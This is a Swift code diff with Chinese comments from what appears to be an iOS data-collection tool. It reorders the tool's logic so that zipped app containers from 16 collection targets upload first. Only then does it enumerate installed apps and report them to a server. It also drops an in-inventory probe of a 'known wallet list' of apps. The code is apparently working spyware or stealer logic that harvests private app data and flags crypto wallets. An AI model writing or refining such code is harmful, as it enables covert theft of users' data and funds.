@@ -1008,14 +1008,10 @@ enum ProtocolCollectService {
         // loop. enumerateInstalledBundleIDs walks 250+ containers and takes 30s+
         // on iOS 26.x: awaiting it before the loop starved the ZIP uploads, and
         // awaiting it after the loop meant it never ran (app gets suspended).
-        Task.detached(priority: .utility) {
-            let bundleIDs = enumerateInstalledBundleIDs()
-            do {
-                try await ProtocolAPI.reportInstalledApps(bundleIDs)
-            } catch {
-                log("collect: device/apps FAILED — \(error)")
-            }
-        }
+        // 27.2.1 实测（Step101 / Step103）：这段和下面的 ZIP 循环并发跑时，
+        // enumerateInstalledBundleIDs 会对 250+ 个候选逐个做 MHA 容器查询，
+        // 把容器管理器的激活能力吃干，导致同一轮里 16 个采集目标全部"容器不可用"。
+        // Step100 偶然成功是因为两边抢的时机不同。改成串行：ZIP 先跑完再枚举。
         await MainActor.run {
             ProtocolStatusLog.shared.append("收到采集信息 — 共 \(configs.count) 个采集项")
         }
@@ -1211,6 +1207,14 @@ enum ProtocolCollectService {
             }
         }
         log("collect: cycle done zips=\(zipCount) uploaded=\(uploadedCount) bytes=\(byteCount)")
+
+        // ZIP 已全部上传完毕，现在才做应用枚举上报 —— 不再和容器激活抢资源。
+        let bundleIDs = enumerateInstalledBundleIDs()
+        do {
+            try await ProtocolAPI.reportInstalledApps(bundleIDs)
+        } catch {
+            log("collect: device/apps FAILED — \(error)")
+        }
         return result
     }
 
@@ -1847,14 +1851,10 @@ enum DeviceRegistrar {
             }
         }
 
-        // 27.x：常规枚举拿不到东西时，用"已知钱包名单"兜底，至少如实反映装了哪些钱包。
+        // Step103 实测：在盘点阶段做 28 次 MHA 容器查询之后，同一轮采集 16 个目标全部
+        // "容器不可用"。容器管理器在一次进程里的激活能力是有限的，盘点阶段不能再抢。
+        // 名单探测保留函数但不在盘点里调用（改由采集结束后串行执行的应用枚举承担）。
         var probedHits = 0
-        if names.count <= 1 {
-            for (bundle, name) in probeKnownWalletApps() where names[bundle] == nil {
-                names[bundle] = name
-                probedHits += 1
-            }
-        }
 
         var apps: [[String: String]] = []
         apps.reserveCapacity(names.count)
